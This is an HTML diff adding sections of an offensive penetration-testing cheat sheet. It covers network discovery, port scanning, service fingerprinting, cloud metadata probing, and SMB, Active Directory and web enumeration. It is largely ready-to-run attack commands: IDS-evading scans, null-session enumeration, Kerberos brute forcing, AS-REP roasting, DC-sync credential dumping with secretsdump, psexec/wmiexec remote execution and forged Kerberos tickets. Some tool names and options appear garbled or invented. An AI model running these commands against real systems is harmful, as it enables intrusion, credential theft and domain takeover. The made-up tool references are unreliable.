+<tr><td>Port scan + web probe</td><td><code>naabu -p - -silent -top-ports 1000</code> then <code>httpx -silent</code></td><td>ProjectDiscovery pipeline</td></tr>
+<tr><td>Manual probe</td><td><code>ncat -nv 203.0.113.5 22</code>, <code>curl -i</code>, <code>/dev/tcp</code></td><td>Banner grab without nmap</td></tr>
+<tr><td>Capture traffic</td><td><code>tcpdump -i any -n</code>, <code>tshark</code></td><td>Passive discovery: what already talks</td></tr>
+<tr><td>Reverse / OS fingerprint</td><td><code>httpx -tech-detect</code>, <code>whatweb</code>, <code>nmap -O</code>, <code>nmap -sV</code></td><td>See S13</td></tr>
+</table></div>
+<h3>Discovery commands worth memorising</h3>
+<pre># LAN sweep (fast, reliable)
+netdiscover -r 192.168.1.0/24
+fping -g 192.168.1.0/24
+nmap -sn 192.168.1.0/24
+nmap -sn -PR 192.168.1.0/24          # ARP-based
+
+# Full TCP port scan
+masscan -p1-65535 --rate=1000 -oG open.txt 192.168.1.0/24
+nmap -p- --min-rate 5000 192.168.1.0/24 -oN full.txt
+nmap -p- --open --reason -oA scan 192.168.1.0/24
+
+# Service + version on found ports
+nmap -sV -sC --version-intensity 5 -p 22,80,443,445,3306,5432,6379,9200 192.168.1.5
+rustscan -a 192.168.1.5 --range 1-65535 --ulimit 5000
+
+# Web-only sweep (fast, no ports)
+naabu -p 80,443,8080,8443 -silent | httpx -silent -status-code -title
+httpx -l hosts.txt -tech-detect -status-code -follow-redirects
+
+# Manual banner
+ncat -nv 203.0.113.5 22
+curl -i http://203.0.113.5:8080/actuator/health
+curl -sk https://203.0.113.5:8443/ | head</pre>
+<div class="warn"><b>Don't scan the whole /16 with -A.</b> Use <code>masscan</code> or <code>nmap -p- --open</code>
+to find hosts cheaply, then <code>nmap -sV -sC</code> only on the ports that are open. That is 10x faster and
+10x quieter.</div>
+</section>
+
+<!-- ============ 12 ============ -->
+<section id="s12" data-n="12"><h2>Port Scanning Strategy</h2>
+<div class="tw"><table>
+<tr><th>Goal</th><th>Command</th></tr>
+<tr><td>Fast open ports, no version</td><td><code>nmap --open -p- -oN ports.txt host</code></td></tr>
+<tr><td>Full TCP, all 65,535</td><td><code>masscan -p1-65535 host</code> / <code>nmap -p- host</code></td></tr>
+<tr><td>Top ports only</td><td><code>nmap --top-ports 100 host</code> / <code>masscan -p1-1000 host</code></td></tr>
+<tr><td>Service + version</td><td><code>nmap -sV -p- host</code> / <code>nmap -sV --version-intensity 5 -p- host</code></td></tr>
+<tr><td>Scripts / defaults</td><td><code>nmap -sC host</code> / <code>nmap --script discovery,auth,vuln host</code></td></tr>
+<tr><td>Aggressive</td><td><code>nmap -A -T4 host</code> (OS + version + scripts + traceroute)</td></tr>
+<tr><td>UDP</td><td><code>nmap -sU --top-ports 20 host</code> (slow; 161, 162, 514, 123, 53, 137, 138, 161)</td></tr>
+<tr><td>TCP + UDP</td><td><code>nmap -sS -sU --top-ports 100 host</code></td></tr>
+<tr><td>Firewall-aware</td><td><code>nmap -sA host</code> (ACK scan), <code>nmap -Pn -n host</code>, <code>nmap --scan-delay 1s host</code></td></tr>
+<tr><td>Stealth / slow</td><td><code>nmap -sS -T1 --scan-delay 5s --max-retries 1 host</code></td></tr>
+<tr><td>Firewalled / filtered</td><td><code>nmap -Pn -p- --max-retries 2 host</code>, <code>masscan --rate 100 host</code></td></tr>
+<tr><td>No DNS resolution</td><td><code>nmap -n -R host</code> (skip DNS, faster)</td></tr>
+<tr><td>Parallel / rate control</td><td><code>nmap --max-rate 5000 --min-rate 5000 -T4 host</code></td></tr>
+<tr><td>Output formats</td><td><code>-oA base</code> (all three), <code>-oN</code>, <code>-oX</code>, <code>-oG</code>, <code>--script -oX</code></td></tr>
+</table></div>
+<h3>Timing cheat sheet</h3>
+<div class="tw"><table>
+<tr><th>-T</th><th>Use</th></tr>
+<tr><td>-T0 / -T1</td><td>Evade IDS, very slow</td></tr>
+<tr><td>-T2 / -T3</td><td>Default-ish, polite</td></tr>
+<tr><td>-T4</td><td>Fast, safe on modern networks</td></tr>
+<tr><td>-T5</td><td>Aggressive, may drop packets / be noisy</td></tr>
+</table></div>
+<div class="note"><b>UDP is where people miss services.</b> 161 (SNMP), 162 (SNMP trap), 123 (NTP), 514 (syslog),
+53 (DNS), 137/138 (NetBIOS), 69 (TFTP), 2049 (NFS). Always scan at least the UDP top-20 when you can.</div>
+</section>
+
+<!-- ============ 13 ============ -->
+<section id="s13" data-n="13"><h2>Service &amp; OS Fingerprinting</h2>
+<h3>Version detection</h3>
+<pre>nmap -sV -p- --version-intensity 0 host        # light, fast
+nmap -sV -p- --version-intensity 5 host        # default
+nmap -sV -p- --version-intensity 9 host        # heavy, slower
+nmap -sV --version-all -p- host                # every probe
+nmap -sV --script +banners host                # banner scripts only</pre>
+<h3>OS detection</h3>
+<pre>nmap -O host                                  # OS + version guess
+nmap -A -T4 host                              # OS + version + scripts + traceroute
+nmap -O --osscan-guess host                   # force closest match
+nmap -O --version-intensity 5 host</pre>
+<h3>HTTP / TLS fingerprinting</h3>
+<pre># Server + version + headers
+curl -i http://host:80/ | head -20
+nmap --script http-server-header,http-title,http-headers,http-open-proxy -p 80,443 host
+
+# Tech stack
+whatweb https://host
+nmap --script http-enum,http-wordpress-plugins,http-joomla,http-drupal,-p 80,443 host
+ffuf -u https://host/FUZZ -w tech.txt -mc 200
+
+# JARM (TLS fingerprinting - like an SSH/HTTP fingerprint for TLS)
+python3 jarm.py host:443
+curl -k -v https://host:443 2&gt;&amp;1 | grep -i "cipher\|TLS"
+
+# SSH fingerprinting / algorithms
+nmap --script ssh-hostkey,ssh2-enum-algos,ssh-auth-methods,ssh-enum-algos -p 22 host
+ssh -vvv user@host 2&gt;&amp;1 | grep -i "remote\|version"
+ncat -nv host 22 | head -1                    # banner
+
+# SMB fingerprinting
+nmap --script smb-os-discovery,smb-protocols,smb2-security-mode,smb2-capabilities -p 445 host
+enum4linux-ng -A host                        # OS, domains, shares, users, policies
+nxc smb host -u '' -p '' -x shares           # null session share list</pre>
+<div class="tw"><table>
+<tr><th>Signal</th><th>Where</th><th>What it tells you</th></tr>
+<tr><td><code>Server:</code> / <code>X-Powered-By:</code> header</td><td>HTTP</td><td>Server software + version</td></tr>
+<tr><td><code>Set-Cookie</code> name pattern</td><td>HTTP</td><td>Framework (PHPSESSID=PHP, JSESSIONID=Java, ASP.NET_SessionId=IIS, Django, Rails)</td></tr>
+<tr><td>Error page content</td><td>HTTP</td><td>Framework + verbose debug</td></tr>
+<tr><td>SSH banner</td><td>SSH</td><td>OpenSSH version, supported algorithms, auth methods</td></tr>
+<tr><td>SMB dialect / signing</td><td>SMB</td><td>OS generation, SMB1 vs SMB2/3, signing required</td></tr>
+<tr><td>LDAP rootDSE</td><td>LDAP</td><td>AD domain, forest, schema, global catalog</td></tr>
+<tr><td>SMTP banner</td><td>SMTP</td><td>MTA + version (Exchange, Postfix, Sendmail)</td></tr>
+<tr><td>SNMP sysDescr</td><td>SNMP</td><td>Device model, OS, uptime, interfaces</td></tr>
+<tr><td>JARM / JA3 / JA3S</td><td>TLS</td><td>Client/server fingerprint - identifies stack precisely</td></tr>
+</table></div>
+<div class="note"><b>Cookie names are the fastest stack tell.</b> <code>JSESSIONID</code> &rarr; Java/Tomcat,
+<code>PHPSESSID</code> &rarr; PHP, <code>ASP.NET_SessionId</code> &rarr; IIS, <code>sessionid</code> &rarr; Django,
+<code>_rails_session</code> &rarr; Rails, <code>connect.sid</code> &rarr; Express/Node. That tells you which
+<code>/actuator</code>, <code>/wp-*</code>, <code>/wp-login.php</code>, <code>/wp-admin</code> paths to probe.</div>
+</section>
+
+<!-- ============ 14 ============ -->
+<section id="s14" data-n="14"><h2>Topology, Routing &amp; Segmentation Clues</h2>
+<div class="tw"><table>
+<tr><th>Clue</th><th>How to find it</th><th>What it reveals</th></tr>
+<tr><td>Default gateway / own subnet</td><td><code>ip route</code>, <code>ip a</code>, <code>route -n</code>, <code>netstat -rn</code></td><td>Local topology</td></tr>
+<tr><td>ARP table</td><td><code>arp -a</code>, <code>ip neigh</code>, <code>netdiscover</code></td><td>Live local hosts</td></tr>
+<tr><td>Traceroute</td><td><code>traceroute host</code>, <code>nmap --traceroute host</code>, <code>mtr host</code></td><td>Hops, NAT boundaries, cloud egress, WAF/IDS placement</td></tr>
+<tr><td>Hostnames in PTR / DNS</td><td><code>dig -x IP</code>, <code>nslookup</code>, <code>dnsrecon -t ptr</code></td><td>Internal naming conventions, AD domain names</td></tr>
+<tr><td>Reverse DNS / SOA serial</td><td><code>dig -t SOA</code>, <code>dig -x</code></td><td>Internal server names, admin email</td></tr>
+<tr><td>Open ports by host role</td><td>Full scan + <code>nmap -sV</code></td><td>Which hosts are servers, which are workstations, which are DCs (53/88/389/445/464)</td></tr>
+<tr><td>Service clustering</td><td>Scan multiple hosts, compare</td><td>Segmentation: web tier, DB tier, DMZ, internal</td></tr>
+<tr><td>Firewall / WAF / IDS behaviour</td><td>Compare scan timing vs direct connection, error codes, rate limiting</td><td>Where filtering lives, whether IDS sees you</td></tr>
+<tr><td>Cloud metadata reachable</td><td><code>curl http://169.254.169.254/</code>, <code>curl http://metadata.google.internal</code></td><td>Cloud instance, role, IAM, tags</td></tr>
+<tr><td>Container network</td><td><code>hostname</code>, <code>/etc/hosts</code>, <code>/proc/1/cgroup</code>, <code>ip route</code></td><td>Container ID, overlay network, k8s node</td></tr>
+<tr><td>VPN / NAT / overlay</td><td><code>ip route</code>, traceroute, <code>ip a</code></td><td>Whether you're behind NAT, VPN, or in a container</td></tr>
+<tr><td>IPv6 exposure</td><td><code>nmap -6</code>, AAAA records</td><td>Often unfiltered IPv6 paths</td></tr>
+<tr><td>Proxy / egress</td><td><code>http_proxy</code> env, <code>curl</code> with proxy, <code>ncat</code> through proxy</td><td>Whether outbound is filtered</td></tr>
+</table></div>
+<h3>Quick topology probes</h3>
+<pre>ip route; ip a; arp -a; netstat -rn
+traceroute -n host ; mtr -n --report host
+dig -x 203.0.113.5 ; dig -t SOA example.com ; dig -t PTR example.com
+nmap -sn 192.168.1.0/24 -oG topo.txt
+for h in $(cat hosts.txt); do echo "$h"; dig -x $h; done
+curl -s http://169.254.169.254/latest/meta-data/
+curl -s http://metadata.google.internal/computeMetadata/v1/ -H "Metadata-Flavor: Google"
+curl -s http://169.254.169.254/openstack/</pre>
+</section>
+
+<!-- ============ 15 ============ -->
+<section id="s15" data-n="15"><h2>Service Enumeration Master Table</h2>
+<p><b>Focus on whatever is open.</b> High-value services, key things to enumerate, and the best tools.</p>
+<div class="tw"><table>
+<tr><th>Service</th><th>Port(s)</th><th>Key things to enumerate</th><th>Tools</th></tr>
+<tr><td><b>DNS</b></td><td>53 (TCP/UDP)</td><td>Zone transfers, subdomains, records, A/AAAA/CNAME/TXT/MX/SRV/PTR, reverse lookups, TTLs, DNSSEC</td><td><code>dnsrecon</code>, <code>dig</code>, <code>amass</code>, <code>subfinder</code>, <code>dnsx</code>, <code>massdns</code>, <code>nslookup</code></td></tr>
+<tr><td><b>SMB / Windows file sharing</b></td><td>445, 139</td><td>Shares, permissions, users, groups, local admins, policies, null sessions, guest auth, signing status, SMB1 vs SMB2/3, domain info, service list, printers</td><td><code>enum4linux-ng</code>, <code>smbmap</code>, <code>nxc</code> (modern <code>crackmapexec</code>), <code>smbclient</code>, <code>rpcclient</code>, <code>smbclient -L</code>, <code>nmap --script smb-*</code>, <code>impacket</code> suite</td></tr>
+<tr><td><b>SNMP</b></td><td>161, 162 (UDP)</td><td>Community strings, sysDescr/sysName/sysServices, interfaces, routing, processes, users, config, ARP table, netstat, listening ports</td><td><code>onesixtyone</code>, <code>snmpwalk</code>, <code>snmpcheck</code>, <code>nmap --script snmp-*</code>, <code>braa</code></td></tr>
+<tr><td><b>LDAP / AD</b></td><td>389, 636, 3268/3269 (GC)</td><td>Users, groups, computers, OUs, domain/forest, SPNs, nested groups, ACLs, anonymous binds, trust info, Kerberos (88)</td><td><code>ldapsearch</code>, <code>ldapdomaindump</code>, <code>admytools</code>, <code>adPEASS-ng</code>, <code>SharpHound</code>, <code>bloodhound.py</code>, <code>sharpc4</code>, <code>rpcclient</code>, <code>nxc ldap</code>, <code>kerbrute</code></td></tr>
+<tr><td><b>FTP</b></td><td>21</td><td>Anonymous login, writable dirs, version, banner, directory listing, upload capability, TLS (FTPS), SFTP (22), default creds, backdoor ports</td><td>Manual <code>ftp</code>/<code>ncat</code>, <code>nmap --script ftp-anon,ftp-syst,ftp-vuln-*</code>, <code>tftp</code>, <code>lftp</code>, <code>sftp</code>, <code>curl ftp://</code></td></tr>
+<tr><td><b>SSH</b></td><td>22</td><td>Version, auth methods (password/keyboard-interactive/publickey), host keys, algorithms, weak configs (weak MAC/cipher/kex), user enumeration, banner, key-based auth</td><td>Banner + <code>nmap --script ssh-hostkey,ssh2-enum-algos,ssh-auth-methods,ssh-enum-algos,ssh-vuln-*</code>, <code>ssh -vvv</code>, <code>hydra</code>, <code>ssh-keygen</code>, <code>ssh-bruteforce</code>, <code>sshkeygen</code></td></tr>
+<tr><td><b>SMTP</b></td><td>25, 587, 465</td><td>User enumeration (VRFY/EXPN/RCPT TO), open relay, banner/version, STARTTLS, auth, mail routing</td><td><code>smtp-user-enum</code>, <code>nmap --script smtp-enum-users,smtp-commands,smtp-open-relay</code>, <code>swaks</code>, <code>sendmail</code>, <code>telnet host 25</code>, <code>ncat</code></td></tr>
+<tr><td><b>HTTP / HTTPS</b></td><td>80, 443, 8080, 8443, 8000, 3000</td><td>Directories, files, tech stack, headers, cookies, endpoints, robots.txt, sitemap.xml, .git, .env, backups, error pages, virtual hosts, methods, params, JS bundles, API endpoints, actuator/debug endpoints</td><td><code>ffuf</code>, <code>gobuster</code>, <code>feroxbuster</code>, <code>kata</code>, <code>nuclei</code>, <code>whatweb</code>, <code>nikto</code>, <code>dirsearch</code>, <code>wfuzz</code>, <code>dirb</code>, <code>arjun</code> (params), <code>ffuf</code> vhost mode</td></tr>
+<tr><td><b>NFS</b></td><td>2049 (+111 rpcbind)</td><td>Exported shares, permissions (rw/root_squash/no_root_squash), uid/gid mapping, writable mounts, sub-mounts, ACLs</td><td><code>showmount -e host</code>, <code>nmap --script nfs-ls,nfs-mount,nfs-info,nfs-showmount,nfs-enumusers</code>, <code>mount -t nfs host:/ /mnt</code>, <code>nfsstat</code>, <code>rpcinfo -p host</code></td></tr>
+<tr><td><b>RDP / WinRM</b></td><td>3389 (RDP), 5985/5986 (WinRM)</td><td>Version, NLA/credential guard status, exposure to internet, default gateway, open sessions, certificate auth</td><td><code>nmap -sV</code>, <code>nmap --script ms-wdd-*,rdp-*,wmi-*</code>, <code>ncat</code>, <code>xfreerdp</code>, <code>evil-winrm</code>, <code>wmiexec</code>, <code>psexec</code>, <code>winrs</code>, <code>rdesktop</code></td></tr>
+<tr><td><b>Databases</b></td><td>1521 (Oracle), 1433 (MSSQL), 3306 (MySQL), 5432 (PG), 27017 (Mongo), 6379 (Redis), 9200 (ES), 11211 (Memcached), 5672 (RabbitMQ), 9092 (Kafka), 5984 (Couch), 7001 (WebLogic)</td><td>Version, default creds, exposed data, anonymous access, no-auth configs, schemas, dumps, users, permissions</td><td><code>nmap --script db-*,mysql-info,ms-sql-info,oracle-sid,redis-info,mongodb-info,memcached-info,cassandra-*</code>, <code>psql</code>, <code>mysql</code>, <code>sqlcmd</code>, <code>sqlplus</code>, <code>mongo</code>, <code>redis-cli</code>, <code>curl</code> for ES/RabbitMQ APIs</td></tr>
+<tr><td><b>Others / misc services</b></td><td>22 (SSH), 111 (rpcbind), 135 (RPC), 548 (AFP), 69 (TFTP), 873 (rsync), 5900 (VNC), 623 (IPMI), 1099 (JMX), 8080 (Jenkins/Tomcat), 9090 (Prometheus), 3000 (Grafana), 5601 (Kibana), 2375/2376 (Docker), 6443 (K8s API), 2379 (etcd), 88 (Kerberos), 464 (Kerberos/kadmin), 2049 (NFS)</td><td>Version, default creds, no-auth, anonymous access, exposed config, admin endpoints, dashboards, APIs</td><td><code>nmap --script *</code>, <code>nmap -sV</code>, <code>curl</code>, <code>ncat</code>, <code>rpcinfo -p</code>, <code>ipmitool</code>, <code>vncviewer</code>, <code>rsync</code>, <code>tftp</code>, <code>curl</code> on API endpoints</td></tr>
+</table></div>
+<div class="note"><b>The table above is your triage list.</b> For every open port: what does this service *say*
+(share, version, user, config, data) and what can I *do* (login, list, write, dump). Enumerate both.</div>
+</section>
+
+<!-- ============ 16 ============ -->
+<section id="s16" data-n="16"><h2>Nmap NSE Script Library (the important ones)</h2>
+<pre># Discovery / default
+nmap -sC host                    # = --script=default
+nmap --script discovery host     # discovery scripts
+nmap --script safe host         # safe subset
+nmap --script auth host         # auth checks
+nmap --script vuln host        # all vuln scripts (noisy)
+nmap --script safe,vuln,auth -p- host
+
+# SMB / Windows
+nmap --script smb-os-discovery -p 445 host
+nmap --script smb-enum-shares,smb-enum-users,smb-enum-groups,smb-enum-services -p 445 host
+nmap --script smb-enum-sessions,smb-enum-processes,smb-enum-printers,smb-enum-domains -p 445 host
+nmap --script smb-security-mode,smb2-security-mode,smb2-capabilities,smb-protocols -p 445 host
+nmap --script smb-ls -p 445 host                    # list shares
+nmap --script smb-vuln-ms17-010,smb-vuln-ms08-070,smb-vuln-cve2017-0144 -p 445 host
+
+# LDAP / AD
+nmap --script ldap-rootdse,ldap-search,ldap-naming-context -p 389 host
+nmap --script ldap-auth,ldap-starttls -p 389 host
+nmap --script ldap-brute -p 389 host
+
+# SNMP
+nmap --script snmp-info,snmp-interfaces,snmp-netstat,snmp-processes,snmp-sysdescr,snmp-wlan,snmp-win32-* -p 161,162 host
+
+# SSH
+nmap --script ssh-hostkey,ssh2-enum-algos,ssh-auth-methods,ssh-enum-algos,ssh-vuln-*,ssh-brute -p 22 host
+
+# HTTP / web
+nmap --script http-enum,http-robots.txt,http-title,http-server-header,http-headers,http-methods -p 80,443 host
+nmap --script http-auth-finder,http-auth,http-cookie-flags,http-userpass -p 80,443 host
+nmap --script http-vuln-cve*,http-wordpress-plugins,http-joomla,http-drupal,http-apache-negotiation -p 80,443 host
+nmap --script http-open-proxy,http-trace,http-header-order,http-git -p 80,443 host
+
+# Databases
+nmap --script mysql-info,mysql-empty-password,mysql-databases,mysql-users,mysql-query,mysql-variables -p 3306 host
+nmap --script ms-sql-info,ms-sql-database,ms-sql-users,ms-sql-query -p 1433 host
+nmap --script postgres-info,postgres-query,postgres-sessions -p 5432 host
+nmap --script oracle-sid,oracle-versions,oracle-max-schema -p 1521 host
+nmap --script redis-info -p 6379 host
+nmap --script mongodb-info -p 27017 host
+nmap --script memcached-info -p 11211 host
+nmap --script cassandra-*,cassandra-cql -p 7000 host
+
+# NFS
+nmap --script nfs-ls,nfs-mount,nfs-info,nfs-showmount,nfs-enumusers,nfs-exports -p 2049 host
+
+# FTP / SMTP / misc
+nmap --script ftp-anon,ftp-syst,ftp-vuln-cve2010-4345,ftp-system -p 21 host
+nmap --script smtp-enum-users,smtp-commands,smtp-open-relay,smtp-versions -p 25 host
+nmap --script ms-wdd-*,rdp-*,vnc-*,wmi-* -p 3389,5900,5985 host
+nmap --script rpcinfo,rpc-grind -p 111,135 host
+nmap --script snmp-enum-users,snmp-enum-groups,snmp-enum-share,snmp-enum-process,snmp-enum-service -p 161 host</pre>
+<div class="tw"><table>
+<tr><th>Script category</th><th>Use</th></tr>
+<tr><td><b>default</b> (<code>-sC</code>)</td><td>Quick, safe, broad - start here</td></tr>
+<tr><td><b>safe</b></td><td>Non-destructive, no rate limits</td></tr>
+<tr><td><b>discovery</b></td><td>Enumerate services, versions, config</td></tr>
+<tr><td><b>auth</b></td><td>Check for default/weak credentials</td></tr>
+<tr><td><b>brute</b></td><td>Password/credential brute force (slow, noisy)</td></tr>
+<tr><td><b>vuln</b></td><td>CVE checks (noisy, false positives - verify)</td></tr>
+<tr><td><b>interactive</b></td><td>Prompt-based, manual</td></tr>
+<tr><td><b>external</b></td><td>Uses an external tool (nbtscan, snmpcheck)</td></tr>
+</table></div>
+<div class="note"><b>Use <code>--script-args</code> to feed creds:</b>
+<pre>nmap --script smb-enum-shares --script-args user=Administrator,pw=Pass -p 445 host
+nmap --script ftp-anon --script-args 'ftpuser=,ftppass=' -p 21 host
+nmap --script snmp-enum-users --script-args snmp-community=public -p 161 host</pre></div>
+</section>
+
+<!-- ============ 17 ============ -->
+<section id="s17" data-n="17"><h2>SMB / Windows Deep Dive</h2>
+<h3>Enumerate</h3>
+<pre># Null / guest session (works when nothing is known)
+enum4linux-ng -A host                    # OS, domains, shares, users, groups, policies, sessions
+enum4linux-ng host                       # standard run
+smbmap -H host                          # list shares + permissions
+smbmap -H host -u guest -p ''           # guest
+smbclient -L //host -N                   # list shares, no auth
+smbclient -N //host/Share               # connect, browse
+nxc smb host -u '' -p '' -x shares     # modern nxc (formerly crackmapexec)
+nxc smb host -u '' -p '' --shares
+nxc smb host -u '' -p '' --groups
+nxc smb host -u '' -p '' --users
+nxc smb host -u '' -p '' --localusers
+nxc smb host -u '' -p '' --sessions
+nxc smb host -u '' -p '' --loggedon-users
+nxc smb host -u '' -p '' --lsa
+nxc smb host -u '' -p '' --policy
+nxc smb host -u '' -p '' --ntlm          # test if NTLM works
+nxc smb host -u '' -p '' --smbv1        # check SMB1
+
+# With creds
+nxc smb host -u Administrator -p 'Pass' --shares --modules spiderjack --spider-dir /share
+nxc smb host -u Administrator -p 'Pass' --sessions --local-users
+nxc smb host -u Administrator -p 'Pass' --lsa --dump
+nxc smb host -d corp.local -u jdoe -p 'Pass' --sessions
+
+# rpcclient (native, no nxc)
+rpcclient -U "" -N host                 # null
+rpcclient -U Administrator%Pass host
+rpcclient -U "" -N host
+  enumdomusers / enumdomgroups / enumlocals / enumshares
+  querydominfo / queryuser / queryinfo / querywkgid
+  queryservice / queryfsinfo / querydom / enumdomains
+
+# smbclient manual
+smbclient //host/Share -U guest
+  ls ; get file ; put file ; mget * ; recursiveputdir ; dir ; help
+
+# Impacket (share access + more)
+python3 smbclient.py corp/jdoe:Pass@host
+python3 smbclient.py -no-bruteforce corp/Administrator:Pass@host
+python3 psexec.py corp/Administrator:Pass@host            # exec
+python3 psexec.py -shell-type psexec64 corp/Administrator:Pass@host
+python3 wmiexec.py corp/Administrator:Pass@host           # wmi
+python3 smbexec.py corp/Administrator:Pass@host           # smb
+python3 atexec.py corp/Administrator:Pass@host
+python3 secretsdump.py -just-dc corp/Administrator:Pass@host    # DC sync
+python3 secretsdump.py -output-hashes corp/Administrator:Pass@host
+python3 secretsdump.py -local-users host
+python3 GetNPUsers.py corp/ -no-pass -usersfile users.txt  # AS-REP roasting
+python3 GetNPUsers.py corp/ -dc-only
+python3 snafflu.py -e corp/Administrator:Pass@host -b 30   # enum + backup
+python3 ticketer.py -nthash &lt;hash&gt; -domain-sid S-1-5-21-... -domain corp.local admin</pre>
+<h3>What to enumerate and why</h3>
+<div class="tw"><table>
+<tr><th>Item</th><th>Why it matters</th></tr>
+<tr><td>Shares + permissions</td><td>Writable = drop files / webshell / persistence</td></tr>
+<tr><td>Null / guest sessions</td><td>Massive info leak when no creds known</td></tr>
+<tr><td>Signing status (SMB1/SMB2/SMB3)</td><td>Signing off = NTLM relaying is possible</td></tr>
+<tr><td>Users + groups + local admins</td><td>Cred spray targets, privilege map</td></tr>
+<tr><td>Policies (min pw length, lockout, max pw age)</td><td>Guessing feasibility, lockout risk</td></tr>
+<tr><td>Session enumeration</td><td>Who is logged in, where</td></tr>
+<tr><td>Service list</td><td>Running services, binaries, paths</td></tr>
+<tr><td>Printers / domains</td><td>Network position, AD structure</td></tr>
+<tr><td>OS + hostname + domain</td><td>Fingerprint, AD naming</td></tr>
+</table></div>
+<div class="warn"><b>SMBv1 / unsigned SMB = relayable.</b> Check <code>Get-SmbServerConfiguration | Select EnableSMB1Protocol, RequireSecuritySignature</code>
+(or <code>nxc smb host --smbv1</code>). If SMB1 is on and signing not required, NTLM relay and SMB relay attacks are viable.</div>
+</section>
+
+<!-- ============ 18 ============ -->
+<section id="s18" data-n="18"><h2>LDAP / Active Directory Deep Dive</h2>
+<h3>Enumerate</h3>
+<pre># Anonymous bind (often allowed)
+ldapsearch -x -H ldap://host -b "" -s root               # rootDSE = domain, forest, schema
+ldapsearch -x -H ldap://host -b "DC=corp,DC=local" -s sub
+ldapsearch -x -H ldap://host -b "DC=corp,DC=local" "(objectClass=user)" -s sub
+ldapsearch -x -H ldap://host -b "DC=corp,DC=local" "(objectClass=group)" -s sub
+ldapsearch -x -H ldap://host -b "DC=corp,DC=local" "(objectClass=computer)" -s sub
+ldapsearch -x -H ldap://host -b "DC=corp,DC=local" "(objectClass=user)" sAMAccountName
+
+# With creds
+ldapsearch -x -H ldap://host -D "corp\jdoe" -w Pass -b "DC=corp,DC=local" "(objectClass=user)"
+
+# Domain dump (best single tool)
+ldapdomaindump -u corp/jdoe -p Pass ldap://host       # HTML + JSON + CSV of everything
+admytools --search user --ldap host --domain corp.local
+adPEASS-ng --search user --ldap host
+bloodhound.py -c All -d corp.local -u jdoe -p Pass --zip bloodhound.zip
+sharpc4 -c All -d corp.local -u jdoe -p Pass -o out.csv
+SharpHound.exe -c All --CollectionMethods All --ZipName bh.zip
+nxc ldap host -u jdoe -p Pass --users --groups --computers --sessions
+nxc ldap host -u '' -p '' --shares --sessions
+
+# Kerberos (88)
+kerbrute users users.txt                          # valid username enumeration
+kerbrute passwords list -dc corp.local -u Administrator -p Pass
+kerbrute bruteforce -dc corp.local -userlist users.txt
+nmap --script krb5-enum-users,krb5-roasting,krb5-krbreproast -p 88 host
+GetNPUsers.py corp/ -no-pass -usersfile users.txt     # AS-REP roasting
+ticketer.py -nthash &lt;hash&gt; -domain-sid S-1-5-21-... -domain corp.local jdoe</pre>
+<h3>BloodHound graph analysis (the payoff)</h3>
+<div class="tw"><table>
+<tr><th>Edge / node</th><th>What it reveals</th></tr>
+<tr><td><b>ACL</b> edges (GenericAll, GenericWrite, WriteDACL, WriteOwner, AllExtendedRights, AddChildToGroup)</td><td>Who can write to whom &rarr; password reset / DC sync / member add</td></tr>
+<tr><td><b>Session</b> edges</td><td>Who is logged in where &r2192; lateral movement map</td></tr>
+<tr><td><b>Local admin</b> / <b>LocalGroup</b></td><td>Which accounts are admin on which hosts</td></tr>
+<tr><td><b>Group</b> membership (nested)</td><td>Indirect privilege, hidden paths</td></tr>
+<tr><td><b>GPO</b> links</td><td>Group policy applied &rarr; scheduled tasks, scripts, startup</td></tr>
+<tr><td><b>Trust</b> edges</td><td>Forest/domain trusts &rarr; cross-domain escalation</td></tr>
+<tr><td><b>Kerberos</b> nodes (SPN, Kerberoastable, AS-REP)</td><td>Roastable targets, ticket types</td></tr>
+<tr><td><b>ACL for "Self"/"Authenticated Users"</b></td><td>Every user can write to a share &rarr; global write = escalation</td></tr>
+</table></div>
+<div class="note"><b>Run BloodHound early.</b> It maps the *entire* privilege graph in one collection, then
+"Find Shortest Path to Domain Admin" and "Find All Paths to Domain Admin" give you the attack plan
+instead of guessing. Collection methods: <code>DCOnly</code>, <code>DomainTrusted</code>, <code>ForestTrusted</code>, <code>LocalAdmin</code>, <code>PSRemoting</code>, <code>Session</code>, <code>GPCAll</code>.</div>
+</section>
+
+<!-- ============ 19 ============ -->
+<section id="s19" data-n="19"><h2>HTTP / HTTPS Deep Dive</h2>
+<h3>Directory / file / endpoint discovery</h3>
+<pre># Classic dir busting
+ffuf -u https://host/FUZZ -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt -mc 200,301,302,403
+ffuf -u https://host/FUZZ -w dirlist.txt -mc all -fc 404 -t 50
+gobuster dir -u https://host -w dirlist.txt -b 404 -k
+feroxbuster --url https://host -w dirlist.txt -x php,html,bak,old,sql,zip,tar,conf,log -s
+dirsearch -u https://host -e php,html,asp,js,conf -t 20
+wfuzz -c -z file,dirlist.txt https://host/FUZZ
+
+# Virtual hosts / subdomain vhost
+ffuf -u https://host -w vhost.txt -H "Host: FU" -fs 0 -mc all
+ffuf -u https://host -w vhost.txt -H "Host: FU" -fs 1000 -mc all
+
+# File extension / backup hunting
+ffuf -u https://host/FUZZ -w ext.txt -mc 200
+ffuf -u https://host/FUZZ -w backup.txt -mc 200        # .bak .old .orig .swp ~ .save
+ffuf -u https://host/FUZZ -w gitfiles.txt              # .git/config .git/index .git/HEAD
+
+# Parameter discovery
+arjun -u https://host/login.php
+ffuf -u https://host/FUZZ -w params.txt -X POST -d "FU=1" -mc 200
+
+# API endpoint discovery
+ffuf -u https://host/api/FUZZ -w api.txt
+curl -s https://host/swagger.json | jq .
+curl -s https://host/openapi.json | jq .
+curl -s https://host/v1/ ; curl -s https://host/v2/
+curl -s https://host/.well-known/ ; curl -s https://host/.well-known/security.txt
+
+# Tech stack + fingerprinting
+whatweb https://host
+nmap --script http-enum,http-robots.txt,http-title,http-server-header,http-headers,http-methods -p 80,443 host
+ffuf -u https://host/FUZZ -w tech.txt -mc 200
+curl -sk https://host | grep -i "generator\|version\|powered"
+
+# Headers / methods / cookies
+curl -I https://host
+curl -X OPTIONS -i https://host
+curl -X TRACE -i https://host
+curl -I -H "Host: internal.example.com" https://host
+curl -I -H "X-Forwarded-For: 127.0.0.1" https://host
+curl -I -H "X-Original-URL: /admin" https://host
+curl -I -H "X-Forwarded-Host: internal" https://host
+
+# Common paths worth checking every time
+/.git/HEAD  /.env  /.env.local  /robots.txt  /sitemap.xml  /.well-known/security.txt
+/wp-login.php  /wp-admin  /wp-config.php.bak  /wp-json/wp/v2/users
+/phpinfo.php  /server-status  /server-info  /.htaccess  /crossdomain.xml
+/actuator  /actuator/health  /actuator/env  /actuator/heapdump  /actuator/mappings
